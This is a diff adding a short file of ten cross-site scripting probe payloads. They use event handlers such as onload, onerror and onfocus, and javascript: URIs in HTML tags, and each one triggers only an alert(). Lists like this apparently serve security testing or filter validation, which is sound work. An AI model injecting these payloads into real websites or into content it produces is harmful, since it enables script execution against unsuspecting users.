@@ -1,0 +1,10 @@
+<svg onload=alert(5)>
+<img src=x onerror=alert(2)>
+javascript:alert(document.domain)
+<iframe src=javascript:alert(1)>
+<body onpageshow=alert(1)>
+<svg><script>alert(9)</script></svg>
+<object data=javascript:alert(1)>
+<embed src=javascript:alert(1)>
+<video><source onerror=alert(7)></video>
+<input autofocus onfocus=alert(8)>
